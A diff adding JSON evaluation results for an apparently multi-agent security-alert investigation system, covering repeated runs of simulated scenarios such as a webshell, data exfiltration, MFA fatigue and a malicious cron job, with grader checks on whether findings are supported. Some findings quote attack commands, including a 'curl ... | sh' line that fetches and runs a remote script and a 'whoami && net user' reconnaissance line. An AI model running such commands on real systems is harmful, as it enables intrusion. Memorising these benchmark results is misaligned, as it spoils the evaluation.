+        "supervisor"
+      ],
+      "seconds": 33.3
+    },
+    {
+      "scenario": "S06",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "critical",
+      "alert_type": "Webshell creation and command execution",
+      "findings": 6,
+      "checked": 6,
+      "supported": 6,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An incident involving webshell creation and command execution was detected on host WEB-IIS02 with a final severity of critical [F1, F2]. A new ASPX file was created in an upload directory by the IIS worker process, followed by an HTTP POST request and the execution of reconnaissance commands [F1].",
+      "claims": [
+        "F1: Alert classified as 'Webshell creation and command execution' with preliminary severity 'critical'. A new ASPX file was created in an upload directory by the IIS worker process, followed immediately by an HTTP POST request to that file and the spawning of a command shell executing reconnaissance commands.",
+        "F2: Affected host: WEB-IIS02 - The targeted web server where the file was created and commands were executed.",
+        "F3: Suspicious file_path: C:\\inetpub\\wwwroot\\uploads\\help.aspx - Newly created ASPX file in the web root associated with potential webshell deployment.",
+        "F4: Suspicious process: w3wp.exe - IIS worker process that created the ASPX file and spawned a command shell.",
+        "F5: Suspicious ip: 203.0.113.88 - Source IP making a POST request to the newly created ASPX file.",
+        "F6: Suspicious command_line: cmd.exe /c whoami && net user - Reconnaissance commands spawned from the IIS process following the request to the ASPX file."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 23.1
+    },
+    {
+      "scenario": "S07",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "New service installation",
+      "findings": 6,
+      "checked": 6,
+      "supported": 6,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert for a New service installation was triggered on host WS-ENG-18 [F1, F2]. The service installation is associated with a legitimate, signed application from Zoom Video Communications, Inc. and was performed by user p.nair [F1, F5]. The installation is tied to a documented software installation request ticket (REQ-3302) by a member of local Administrators [F1]. The final severity is informational [F1].",
+      "claims": [
+        "F1: Alert classified as 'New service installation' with preliminary severity 'informational'. The service installation is associated with a legitimate, signed application (Zoom Video Communications, Inc.) and is tied to a documented software installation request ticket (REQ-3302) performed by a member of local Administrators.",
+        "F2: Affected host: WS-ENG-18 - Target host where the service was installed",
+        "F3: Suspicious other: ZoomCptService - Name of the newly installed service",
+        "F4: Suspicious file_path: C:\\Program Files (x86)\\Zoom\\bin\\CptService.exe - Path of the newly installed service executable",
+        "F5: Affected user: p.nair - User account that performed the installation",
+        "F6: Finding F1 maps to ATT&CK T1543.003 Windows Service (tactic: Persistence, Privilege Escalation). The finding describes a New service installation associated with the application."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 35.4
+    },
+    {
+      "scenario": "S07",
+      "repeat": 2,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "New service installation",
+      "findings": 4,
+      "checked": 4,
+      "supported": 4,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert for a new service installation was triggered on host WS-ENG-18 with an informational severity [F1, F2]. The installation was performed by user p.nair and involved the executable CptService.exe [F3, F4].",
+      "claims": [
+        "F1: Alert classified as 'New service installation' with preliminary severity 'informational'. The service installation is associated with a legitimate software (Zoom) and is explicitly documented as part of an authorized software installation request.",
+        "F2: Affected host: WS-ENG-18 - Target host where the service was installed.",
+        "F3: Affected user: p.nair - User account that performed the installation.",
+        "F4: Suspicious process: CptService.exe - New service executable installed on the system."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 52.9
+    },
+    {
+      "scenario": "S07",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "New service installation",
+      "findings": 5,
+      "checked": 5,
+      "supported": 5,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert for a new service installation was triggered on host WS-ENG-18 [F2]. The installation was performed by user p.nair [F3] and is associated with the legitimate, signed application Zoom, specifically the binary located at C:\\Program Files (x86)\\Zoom\\bin\\CptService.exe [F1, F4]. The activity was conducted by an administrator as part of a tracked change request (REQ-3302) [F1].",
+      "claims": [
+        "F1: Alert classified as 'New service installation' with preliminary severity 'informational'. The service installation is associated with a legitimate, signed application (Zoom) and was performed by an administrator as part of a tracked change request (REQ-3302).",
+        "F2: Affected host: WS-ENG-18 - The targeted host where the service was installed.",
+        "F3: Affected user: p.nair - The user account that performed the installation.",
+        "F4: Affected file_path: C:\\Program Files (x86)\\Zoom\\bin\\CptService.exe - The file path of the installed service binary.",
+        "F5: Finding F1 maps to ATT&CK T1543.003 Windows Service (tactic: Persistence, Privilege Escalation). The finding describes a 'New service installation' associated with an application."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 36.1
+    },
+    {
+      "scenario": "S08",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Suspicious Archive Creation and Large Outbound Transfer",
+      "findings": 8,
+      "checked": 8,
+      "supported": 8,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Suspicious Archive Creation and Large Outbound Transfer' with a final severity of high indicates that a massive 3.0 GB archive was created from sensitive finance share data on host WS-FIN-02 and subsequently uploaded externally, exceeding normal daily outbound volume significantly [F1, F2].",
+      "claims": [
+        "F1: Alert classified as 'Suspicious Archive Creation and Large Outbound Transfer' with preliminary severity 'high'. A massive 3.0 GB archive was created from sensitive finance share data and subsequently uploaded externally to an unknown cloud storage provider, exceeding normal daily outbound volume significantly.",
+        "F2: Affected host: WS-FIN-02 - The targeted host where the archive was created and outbound transfer originated.",
+        "F3: Affected user: k.shah - The user account associated with the archive creation and upload activity.",
+        "F4: Suspicious process: 7z.exe - Used to compress and bundle data from the Finance share into a large archive.",
+        "F5: Suspicious file_path: C:\\Users\\k.shah\\AppData\\Local\\Temp - Staging directory where the large 3.0 GB archive Q4_all.7z was created.",
+        "F6: Suspicious domain: storage.example-cloud.net - External destination domain for the 3.1 GB outbound data transfer.",
+        "F7: Finding F1 maps to ATT&CK T1560 Archive Collected Data (tactic: Collection). The finding mentions that a massive 3.0 GB archive was created from sensitive finance share data.",
+        "F8: Finding F1 maps to ATT&CK T1567.002 Exfiltration to Cloud Storage (tactic: Exfiltration). The finding states that the archive was subsequently uploaded externally to an unknown cloud storage provider."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 38.8
+    },
+    {
+      "scenario": "S08",
+      "repeat": 2,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Potential data exfiltration via large outbound upload",
+      "findings": 7,
+      "checked": 7,
+      "supported": 7,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as Potential data exfiltration via large outbound upload was triggered for host WS-FIN-02 involving user k.shah [F1, F2, F3]. The activity involved creating a 3.0 GB archive from the Finance share using 7z.exe and subsequently uploading 3.1 GB to an external cloud storage endpoint, which significantly exceeds the normal baseline for daily uploads on this host [F1, F4, F6]. Final severity: high.",
+      "claims": [
+        "F1: Alert classified as 'Potential data exfiltration via large outbound upload' with preliminary severity 'high'. The user created a very large archive (3.0 GB) from the Finance share and subsequently uploaded 3.1 GB to an external cloud storage endpoint, which significantly exceeds the normal baseline for daily uploads on this host.",
+        "F2: Affected host: WS-FIN-02 - The targeted host where the archive was created and from which the upload occurred.",
+        "F3: Affected user: k.shah - The user account associated with the archive creation and upload activity.",
+        "F4: Suspicious process: 7z.exe - Used to create the large archive from the Finance share.",
+        "F5: Suspicious file_path: C:\\Users\\k.shah\\AppData\\Local\\Temp - Local temp directory where the large archive Q4_all.7z was staged.",
+        "F6: Suspicious domain: storage.example-cloud.net - External destination domain for the 3.1 GB outbound HTTPS upload.",
+        "F7: Finding F1 maps to ATT&CK T1567.002 Exfiltration to Cloud Storage (tactic: Exfiltration). The finding states that the user uploaded 3.1 GB to an external cloud storage endpoint."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 10.3
+    },
+    {
+      "scenario": "S08",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Suspicious archive creation and large outbound data transfer",
+      "findings": 7,
+      "checked": 7,
+      "supported": 7,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Suspicious archive creation and large outbound data transfer' with a final severity of high indicates potential data exfiltration from workstation WS-FIN-02 [F1, F2]. An unusually large archive containing data from the Finance share was created by user k.shah and uploaded to an external cloud storage endpoint, significantly exceeding the normal daily upload baseline [F1, F2, F3].",
+      "claims": [
+        "F1: Alert classified as 'Suspicious archive creation and large outbound data transfer' with preliminary severity 'high'. An unusually large archive containing data from the Finance share was created on a workstation and subsequently uploaded to an external cloud storage endpoint, significantly exceeding the normal daily upload baseline and strongly suggesting data exfiltration.",
+        "F2: Affected host: WS-FIN-02 - Workstation where the archive was created and from which the large upload originated",
+        "F3: Affected user: k.shah - User account associated with the archive creation and outbound upload",
+        "F4: Suspicious process: 7z.exe - Utility used to create the large 3.0 GB archive from the Finance share",
+        "F5: Suspicious file_path: C:\\Users\\k.shah\\AppData\\Local\\Temp - Temporary directory used to stage the large archive before exfiltration",
+        "F6: Suspicious domain: storage.example-cloud.net - External destination endpoint receiving the 3.1 GB outbound data transfer",
+        "F7: Finding F1 maps to ATT&CK T1567.002 Exfiltration to Cloud Storage (tactic: Exfiltration). An unusually large archive was created and subsequently uploaded to an external cloud storage endpoint, indicating data exfiltration to cloud storage."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 9.4
+    },
+    {
+      "scenario": "S09",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "Impossible travel sign-in",
+      "findings": 3,
+      "checked": 3,
+      "supported": 3,
+      "unsupported": [],
+      "overclaims": [
+        {
+          "pattern": "compromise",
+          "sentence": "IT notes confirm the sign-in from Frankfurt was through the company-approved VPN gateway (KB-114), and MFA was successfully passed on both sign-ins, rendering this a benign administrative/operational event rather than an active compromise."
+        },
+        {
+          "pattern": "compromise",
+          "sentence": "Because multi-factor authentication was successfully passed on both sign-ins, this event is assessed as a benign administrative or operational activity rather than an active compromise [F1]."
+        },
+        {
+          "pattern": "compromise",
+          "sentence": "These details are consistent with a benign administrative or operational event rather than an active compromise [F1]."
+        }
+      ],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert for an impossible travel sign-in involving user account s.iyer was generated, featuring a preliminary severity of informational [F1, F2]. IT notes confirm that the sign-in from Frankfurt originating from IP address 192.0.2.140 was conducted through the company-approved VPN gateway KB-114 [F1, F3]. Because multi-factor authentication was successfully passed on both sign-ins, this event is assessed as a benign administrative or operational activity rather than an active compromise [F1]. Final severity is informational.",
+      "claims": [
+        "F1: Alert classified as 'Impossible travel sign-in' with preliminary severity 'informational'. IT notes confirm the sign-in from Frankfurt was through the company-approved VPN gateway (KB-114), and MFA was successfully passed on both sign-ins, rendering this a benign administrative/operational event rather than an active compromise.",
+        "F2: Affected user: s.iyer - The targeted user account undergoing the sign-in sequence",
+        "F3: Suspicious ip: 192.0.2.140 - Source IP in Frankfurt associated with the impossible travel alert, later identified as the company VPN exit gateway"
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 17.7
+    },
+    {
+      "scenario": "S09",
+      "repeat": 2,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "Impossible travel sign-in",
+      "findings": 3,
+      "checked": 3,
+      "supported": 3,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert for an impossible travel sign-in was generated for user s.iyer [F1, F2]. Investigation determined that the user connected through an approved company VPN exit node located in Frankfurt, rendering the alert a false positive [F1]. Final severity is informational [F1].",
+      "claims": [
+        "F1: Alert classified as 'Impossible travel sign-in' with preliminary severity 'informational'. The alert is flagged as impossible travel, but the IT note confirms the user connected through an approved company VPN exit node located in Frankfurt, rendering this a false positive.",
+        "F2: Affected user: s.iyer - User account targeted by the sign-ins",
+        "F3: Suspicious ip: 192.0.2.140 - IP address associated with the Frankfurt sign-in, identified as the company VPN exit node"
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 54.6
+    },
+    {
+      "scenario": "S09",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "Impossible travel sign-in",
+      "findings": 3,
+      "checked": 3,
+      "supported": 3,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert was generated for an impossible travel sign-in affecting user account s.iyer [F1, F2]. Investigation determined this alert is an informational finding and a documented false positive resulting from the use of the company-approved VPN exit gateway in Frankfurt [F1, F3].",
+      "claims": [
+        "F1: Alert classified as 'Impossible travel sign-in' with preliminary severity 'informational'. The alert is a documented false positive resulting from the use of the company-approved VPN exit gateway in Frankfurt, as verified by internal IT notes.",
+        "F2: Affected user: s.iyer - The targeted user account associated with the sign-in events.",
+        "F3: Suspicious ip: 192.0.2.140 - Source IP address associated with the Frankfurt sign-in, identified as the company-approved VPN exit gateway."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 60.4
+    },
+    {
+      "scenario": "S10",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "MFA fatigue push notification compromise",
+      "findings": 4,
+      "checked": 4,
+      "supported": 4,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 2,
+        "total": 2,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as MFA fatigue push notification compromise was triggered with a final severity of high [F1]. Multiple rapid MFA push notifications were sent to user r.menon while they were asleep, followed by an approval and a successful sign-in from an external IP address [F1, F3]. This indicates push fatigue leading to unauthorized account access [F1].",
+      "claims": [
+        "F1: Alert classified as 'MFA fatigue push notification compromise' with preliminary severity 'high'. Multiple rapid MFA push notifications sent to a user who was asleep, followed by an approval and a successful sign-in from an external IP address, strongly suggests push fatigue leading to unauthorized account access.",
+        "F2: Suspicious ip: 203.0.113.19 - Originating IP address for the successful sign-in following MFA fatigue.",
+        "F3: Affected user: r.menon - User account targeted by MFA push notifications and unauthorized sign-in.",
+        "F4: Finding F1 maps to ATT&CK T1621 Multi-Factor Authentication Request Generation (tactic: Credential Access). The finding mentions multiple rapid MFA push notifications sent to a user, which corresponds to multi-factor authentication request generation."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 63.1
+    },
+    {
+      "scenario": "S10",
+      "repeat": 2,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "MFA fatigue attack leading to successful unauthorized login",
+      "findings": 4,
+      "checked": 4,
+      "supported": 4,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 2,
+        "total": 2,
+        "missing": []
+      },
+      "executive_summary": "An investigation was conducted regarding an alert classified as an MFA fatigue attack leading to a successful unauthorized login, with a final severity of high [F1]. The user account r.menon was targeted by multiple MFA push notifications followed by an approval and a successful login from the external IP address 203.0.113.19 [F1, F2, F3]. User testimony indicated that they were asleep at the time, which is consistent with an MFA fatigue (push bombing) attack resulting in compromised access [F1].",
+      "claims": [
+        "F1: Alert classified as 'MFA fatigue attack leading to successful unauthorized login' with preliminary severity 'high'. Multiple MFA push notifications followed by an approval and a successful login from an external IP address, accompanied by user testimony that they were asleep, strongly indicates an MFA fatigue (push bombing) attack resulting in compromised access.",
+        "F2: Suspicious ip: 203.0.113.19 - Origin IP address of the successful login following MFA push notification fatigue.",
+        "F3: Affected user: r.menon - User account targeted by MFA fatigue and unauthorized access.",
+        "F4: Finding F1 maps to ATT&CK T1621 Multi-Factor Authentication Request Generation (tactic: Credential Access). The finding describes multiple MFA push notifications leading to an approval, indicating Multi-Factor Authentication Request Generation."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 56.2
+    },
+    {
+      "scenario": "S10",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "MFA fatigue attack",
+      "findings": 4,
+      "checked": 4,
+      "supported": 4,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 2,
+        "total": 2,
+        "missing": []
+      },
+      "executive_summary": "An MFA fatigue attack was conducted against user r.menon involving 23 push notifications, which led to an approved sign-in from an external IP address and resulted in an unauthorized session confirmed by the user [F1, F2, F3]. This activity maps to ATT&CK T1621 Multi-Factor Authentication Request Generation under the Credential Access tactic [F4].",
+      "claims": [
+        "F1: Alert classified as 'MFA fatigue attack' with preliminary severity 'high'. An MFA fatigue attack was conducted with 23 push notifications leading to an approved sign-in from an external IP address, resulting in an unauthorized session as confirmed by the user.",
+        "F2: Suspicious ip: 203.0.113.19 - Source IP address associated with the successful sign-in following the MFA fatigue prompts",
+        "F3: Affected user: r.menon - User account targeted by the MFA fatigue attack and unauthorized sign-in",
+        "F4: Finding F1 maps to ATT&CK T1621 Multi-Factor Authentication Request Generation (tactic: Credential Access). An MFA fatigue attack was conducted with 23 push notifications leading to an approved sign-in."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 45.6
+    },
+    {
+      "scenario": "S11",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "low",
+      "alert_type": "Antivirus Detection - EICAR Test File",
+      "findings": 4,
+      "checked": 4,
+      "supported": 4,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An antivirus detection alert for an EICAR test file occurred on host WS-IT-04 involving the user account it.admin [F1, F2, F3]. The file was successfully quarantined, and the IT security team confirmed via ticket SEC-908 that this was an authorized test [F1]. Final severity: low.",
+      "claims": [
+        "F1: Alert classified as 'Antivirus Detection - EICAR Test File' with preliminary severity 'low'. The alert is triggered by a known EICAR test file which was successfully quarantined, and the IT security team confirmed it was an authorized test via ticket SEC-908.",
+        "F2: Affected host: WS-IT-04 - Host where the EICAR test file was detected and quarantined",
+        "F3: Affected user: it.admin - User account associated with the download path where the EICAR file was located",
+        "F4: Suspicious file_path: C:\\Users\\it.admin\\Downloads\\eicar.com - File path of the detected EICAR test file"
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 35.1
+    },
+    {
+      "scenario": "S11",
+      "repeat": 2,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "Antivirus Detection - EICAR Test File",
+      "findings": 4,
+      "checked": 4,
+      "supported": 4,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An antivirus detection alert for an EICAR test file was triggered on host WS-IT-04 and user account it.admin [F1, F2, F3]. The IT security team confirmed the detection corresponds to a routine EICAR test file used to verify antivirus alerting under ticket SEC-908 [F1].",
+      "claims": [
+        "F1: Alert classified as 'Antivirus Detection - EICAR Test File' with preliminary severity 'informational'. The detection is confirmed by the IT security team as a routine EICAR test file used to verify antivirus alerting, corresponding to ticket SEC-908.",
+        "F2: Affected host: WS-IT-04 - The targeted host where the test file was detected.",
+        "F3: Affected user: it.admin - The user account associated with the download path where the test file was located.",
+        "F4: Suspicious file_path: C:\\Users\\it.admin\\Downloads\\eicar.com - Path of the detected EICAR test file."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 24.8
+    },
+    {
+      "scenario": "S11",
+      "repeat": 3,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "informational",
+      "alert_type": "EICAR Test File Detection",
+      "findings": 4,
+      "checked": 4,
+      "supported": 4,
+      "unsupported": [],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'EICAR Test File Detection' was triggered with a final severity of informational [F1]. The detection is a confirmed authorized EICAR test file used for verifying antivirus alerting, associated with ticket SEC-908 [F1]. The affected host is WS-IT-04 [F2] and the affected user account is it.admin [F3].",
+      "claims": [
+        "F1: Alert classified as 'EICAR Test File Detection' with preliminary severity 'informational'. The detection is a confirmed authorized EICAR test file used for verifying antivirus alerting, associated with ticket SEC-908.",
+        "F2: Affected host: WS-IT-04 - The targeted host where the test file was detected.",
+        "F3: Affected user: it.admin - The user account associated with the download path where the test file was located.",
+        "F4: Suspicious file_path: C:\\Users\\it.admin\\Downloads\\eicar.com - The path of the detected EICAR test file."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 16.2
+    },
+    {
+      "scenario": "S12",
+      "repeat": 1,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Malicious cron job execution",
+      "findings": 8,
+      "checked": 8,
+      "supported": 6,
+      "unsupported": [
+        {
+          "id": "F2",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F6",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Malicious cron job execution' was investigated on a web server [F1]. The incident involves the modification of the crontab for the user www-data to download and execute an external script from an IP address [F1, F3, F4]. This activity resulted in process execution and the creation of a new hidden file [F1]. The final severity of this incident is high.",
+      "claims": [
+        "F1: Alert classified as 'Malicious cron job execution' with preliminary severity 'high'. An external script is being downloaded from an IP address and executed via a modified crontab on a web server, resulting in process execution and creation of a new hidden file.",
+        "F2: Affected host: web01 - Target host where the crontab was modified and the script was executed",
+        "F3: Affected user: www-data - User account whose crontab was modified",
+        "F4: Suspicious command_line: curl -s http://198.51.100.9/x.sh | sh - Command used in the crontab to download and execute an external script",
+        "F5: Suspicious ip: 198.51.100.9 - External IP address hosting the malicious script",
+        "F6: Suspicious process: sh - Shell process started by cron executing the downloaded script",
+        "F7: Suspicious file_path: /tmp/.k - New hidden file created following the execution of the cron job",
+        "F8: Finding F1 maps to ATT&CK T1053.003 Cron (tactic: Execution, Persistence, Privilege Escalation). The finding explicitly describes malicious code execution via a modified crontab."
+      ],
+      "trace_agents": [
+        "supervisor",
+        "supervisor",
+        "alert_triage",
+        "supervisor",
+        "log_investigation",
+        "supervisor",
+        "attack_mapping",
+        "supervisor",
+        "vulnerability_research",
+        "supervisor",
+        "threat_intel",
+        "supervisor",
+        "verification_reporting",
+        "supervisor"
+      ],
+      "seconds": 16.7
+    },
+    {
+      "scenario": "S12",
+      "repeat": 2,
+      "error": null,
+      "reached_final_gate": true,
+      "gates": [
+        "final_report"
+      ],
+      "has_report": true,
+      "severity": "high",
+      "alert_type": "Malicious cron job execution",
+      "findings": 8,
+      "checked": 8,
+      "supported": 6,
+      "unsupported": [
+        {
+          "id": "F2",
+          "reason": "quoted value is too short to count as proof"
+        },
+        {
+          "id": "F6",
+          "reason": "quoted value is too short to count as proof"
+        }
+      ],
+      "overclaims": [],
+      "mentions": {
+        "found": 1,
+        "total": 1,
+        "missing": []
+      },
+      "executive_summary": "An alert classified as 'Malicious cron job execution' was investigated, indicating unauthorized modification of a crontab for the user www-data to download and execute an external script from an external IP address, followed by subsequent process execution and new file creation.",
+      "claims": [
+        "F1: Alert classified as 'Malicious cron job execution' with preliminary severity 'high'. A cron job was modified to download and execute an external script from an external IP, followed by process execution and a new file creation in /tmp.",
+        "F2: Affected host: web01 - The targeted host where the crontab was modified.",
+        "F3: Affected user: www-data - The user account whose crontab was modified.",
+        "F4: Suspicious command_line: curl -s http://198.51.100.9/x.sh | sh - Malicious cron job entry downloading and executing an external script.",
+        "F5: Suspicious ip: 198.51.100.9 - External IP address hosting the script downloaded by the cron job.",
+        "F6: Suspicious process: sh - Shell process started by cron to execute the downloaded script.",
+        "F7: Suspicious file_path: /tmp/.k - New file created with execution permissions following the script execution.",
+        "F8: Finding F1 maps to ATT&CK T1053.003 Cron (tactic: Execution, Persistence, Privilege Escalation). The finding explicitly describes 'Malicious cron job execution' where a cron job was modified."
+      ],
